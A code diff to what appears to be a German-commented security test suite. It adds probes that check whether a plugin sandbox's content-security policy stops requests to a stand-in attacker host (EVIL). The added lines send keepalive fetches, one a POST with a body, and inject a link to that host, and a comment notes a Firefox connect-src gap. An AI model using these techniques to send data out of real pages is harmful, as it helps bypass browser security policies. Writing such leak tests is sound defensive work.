@@ -106,6 +106,15 @@ const PROBES = {
     nachbar: async () => (await fetch(`${EVIL}/x?umleitung=${APP}/plugins/andere/api/leck-rueck`)).status,
   },
   fremderHost: { fetch: async () => (await fetch(`${EVIL}/leck-freigabe`)).status },
+  // Eigene Gruppe: Firefox 141 prüft `connect-src` hier nicht
+  keepalive: {
+    lesen: async () => (await fetch(`${EVIL}/leck-keepalive`, { mode: 'no-cors', keepalive: true })).type,
+    senden: async () => (await fetch(`${EVIL}/leck-keepalive-post`, { mode: 'no-cors', keepalive: true, method: 'POST', body: 'x' })).type,
+  },
+  neuesFenster: {
+    // Der Test klickt wirklich, ein Skriptklick gälte als Pop-up
+    link: () => (document.body.prepend(Object.assign(document.createElement('a'), { id: 'fremd', href: `${EVIL}/leck-link`, target: '_blank', textContent: 'fremd' })), 'bereit'),
+  },
   vorverbinden: {
     preconnect: async () => {
       document.head.append(Object.assign(document.createElement('link'), { rel: 'preconnect', href: EVIL }));
